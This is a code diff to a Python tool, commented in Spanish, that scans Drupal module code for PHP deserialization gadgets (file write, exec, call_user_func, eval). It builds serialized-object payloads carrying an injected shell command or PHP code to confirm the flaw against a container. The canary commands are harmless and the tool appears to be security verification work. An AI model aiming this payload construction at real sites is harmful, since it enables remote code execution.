@@ -2595,10 +2595,14 @@ def verify_drupal_deserialization(
     on_step: Optional[Callable[[str], None]] = None, budget_s: float = 1200.0,
 ) -> WpVerifyResult:
     """Decimotercera clase de Drupal ("poco a poco"): equivalente a
-    verify_wordpress_deserialization. Mismo escaneo estatico del codigo real del modulo
-    (find_file_write_gadget, ver deserialize_gadgets.py) seguido de la misma prueba dinamica
-    dura: construir el objeto PHP serializado de verdad y confirmar leyendo el fichero REAL
-    dentro del contenedor."""
+    verify_wordpress_deserialization. Mismo escaneo estatico GENERALIZADO del codigo real del
+    modulo/core (find_all_gadgets, ver deserialize_gadgets.py -- file_write/exec/call_func/
+    eval_code/method_call) seguido de la misma prueba dinamica dura para los tipos
+    autocontenidos: construir el objeto PHP serializado de verdad y confirmar leyendo el
+    fichero REAL dentro del contenedor. Los gadgets "method_call" (punto de ENTRADA de una
+    cadena POP de varias clases, no un sink en si mismo -- ver deserialize_gadgets.py) se
+    reportan como hallazgo diagnostico unicamente: build_payload() se niega a fabricarles un
+    payload, asi que nunca se intenta una entrega dinamica para ellos ni se marca verified."""
     step = on_step or (lambda _m: None)
     pre = _check_prereqs(module_source_dir, slug)
     if pre is not None:
@@ -2606,24 +2610,65 @@ def verify_drupal_deserialization(
     res = WpVerifyResult()
     t0 = time.time()
 
-    from .deserialize_gadgets import find_file_write_gadget, build_php_serialized_object
+    from .deserialize_gadgets import find_all_gadgets, build_payload as _build_deser_payload
     from .wpverify import _SERIAL_HINTS
     module_root = os.path.join(module_source_dir, slug)
-    step("escaneando el codigo real en busca de un gadget de deserializacion (clase con "
-         "__wakeup()/__destruct() que escriba a fichero)...")
-    gadget = find_file_write_gadget(module_root)
-    if gadget is None:
+    step("escaneando el codigo real (incluyendo vendor/) en busca de gadgets de "
+         "deserializacion (file_write / exec / call_func / eval_code / method_call)...")
+    gadgets = find_all_gadgets(module_root, limit=5)
+    if not gadgets:
         res.detail = ("no se encontro ningun gadget de deserializacion en el codigo del modulo "
-                      "(una clase con __wakeup()/__destruct() que escriba una propiedad publica "
-                      "a una ruta publica via file_put_contents())")
+                      "(una clase con __wakeup()/__destruct() que escriba/ejecute/llame via una "
+                      "propiedad publica, protegida, privada o dinamica, incluyendo una llamada "
+                      "a metodo sobre una propiedad-objeto)")
         res.limitations.append("la verificacion de deserializacion SOLO cubre gadgets dentro del "
                                "propio codigo del modulo (no cadenas de librerias de terceros); "
                                "si el modulo no trae una clase asi, no hay nada que verificar "
                                "sin inventarse una cadena que no esta")
         return res
-    step(f"gadget encontrado: clase '{gadget.full_class_name}' en {gadget.file}:{gadget.line} "
-         f"({gadget.magic_method} -> file_put_contents($this->{gadget.path_prop}, "
-         f"$this->{gadget.content_prop}))")
+
+    # method_call es un punto de ENTRADA de una cadena POP de varias clases, no un sink
+    # autocontenido (ver deserialize_gadgets.py) -- si es lo UNICO encontrado, no hay nada
+    # accionable que mandar dinamicamente sin inventarse la segunda clase que completaria
+    # la cadena, asi que se reporta como diagnostico y se para aqui (sin tocar la red).
+    actionable = [g for g in gadgets if g.gadget_type != "method_call"]
+    chain_entry_only = [g for g in gadgets if g.gadget_type == "method_call"]
+    if not actionable:
+        g0 = chain_entry_only[0]
+        res.detail = (f"se encontro un punto de entrada de cadena POP candidato -- clase "
+                      f"'{g0.full_class_name}' en {g0.file}:{g0.line} ({g0.magic_method} -> "
+                      f"$this->{g0.obj_prop}->{g0.called_method}(...)) -- pero completar la "
+                      f"cadena en un efecto real (escritura/exec) requeriria una SEGUNDA clase "
+                      f"gadget que implemente '{g0.called_method}' de forma peligrosa; este "
+                      f"modulo no busca esa segunda clase (ver deserialize_gadgets.py), asi que "
+                      f"no se intenta ninguna entrega dinamica -- hallazgo diagnostico, no "
+                      f"verificado")
+        res.limitations.append("se encontro una clase con __wakeup()/__destruct() que llama a "
+                               "un metodo sobre una propiedad-objeto (candidato de cadena POP), "
+                               "pero verificar esto de verdad requeriria localizar una segunda "
+                               "clase gadget compatible en todo el codigo disponible -- fuera "
+                               "del alcance de esta heuristica de una sola clase")
+        res.evidence["gadgets_cadena_candidatos"] = [
+            {"clase": g.full_class_name, "ubicacion": f"{g.file}:{g.line}",
+             "metodo_magico": g.magic_method, "propiedad_objeto": g.obj_prop,
+             "metodo_llamado": g.called_method, "visibilidad": g.visibility}
+            for g in chain_entry_only]
+        res.ok = True
+        return res
+
+    gadget = actionable[0]
+    _gtype_desc = {
+        "file_write": f"file_put_contents($this->{gadget.path_prop}, $this->{gadget.content_prop})",
+        "exec":       f"{gadget.exec_func}($this->{gadget.cmd_prop})",
+        "call_func":  f"call_user_func($this->{gadget.func_prop}"
+                      + (f", $this->{gadget.arg_prop})" if gadget.arg_prop else ")"),
+        "eval_code":  f"eval($this->{gadget.code_prop})",
+    }.get(gadget.gadget_type, gadget.gadget_type)
+    step(f"gadget encontrado [{gadget.gadget_type}]: clase '{gadget.full_class_name}' en "
+         f"{gadget.file}:{gadget.line} ({gadget.magic_method} -> {_gtype_desc})")
+    if chain_entry_only:
+        step(f"({len(chain_entry_only)} punto(s) de entrada de cadena POP adicionales "
+             f"encontrados pero no accionables -- ver 'gadgets_cadena_candidatos' en evidence)")
 
     serial_param = serial_param_hint or _pick_param(parameters, _SERIAL_HINTS)
 
@@ -2635,15 +2680,30 @@ def verify_drupal_deserialization(
 
         secret = secrets.token_hex(16)
         canary_path = f"/tmp/binoracle_deser_{_token()}.txt"
-        payload_obj = build_php_serialized_object(gadget, canary_path, secret)
+        touch_cmd = f"touch {canary_path} && echo {secret} > {canary_path}"
+        if gadget.gadget_type == "file_write":
+            payload_obj = _build_deser_payload(gadget, file_path=canary_path, file_content=secret)
+        elif gadget.gadget_type in ("exec", "call_func"):
+            payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
+        elif gadget.gadget_type == "eval_code":
+            payload_obj = _build_deser_payload(
+                gadget, php_code=f"file_put_contents('{canary_path}','{secret}');")
+        else:
+            payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
         m = (http_method or "POST").upper()
         res.evidence.update({
             "login_bajo_privilegio": boot.sub_user, "login_bajo_privilegio_password": boot.sub_pass,
-            "gadget_clase": gadget.full_class_name, "gadget_metodo": gadget.magic_method,
+            "gadget_clase": gadget.full_class_name, "gadget_tipo": gadget.gadget_type,
+            "gadget_metodo": gadget.magic_method,
             "gadget_ubicacion": f"{gadget.file}:{gadget.line}", "canary_path": canary_path,
             "canary_secret": secret, "objeto_serializado": payload_obj,
             "serial_param": serial_param or "(cuerpo crudo)", "metodo": m, "endpoint": endpoint,
         })
+        if chain_entry_only:
+            res.evidence["gadgets_cadena_candidatos"] = [
+                {"clase": g.full_class_name, "ubicacion": f"{g.file}:{g.line}",
+                 "metodo_magico": g.magic_method, "propiedad_objeto": g.obj_prop,
+                 "metodo_llamado": g.called_method} for g in chain_entry_only]
 
         tried = []
         found = False
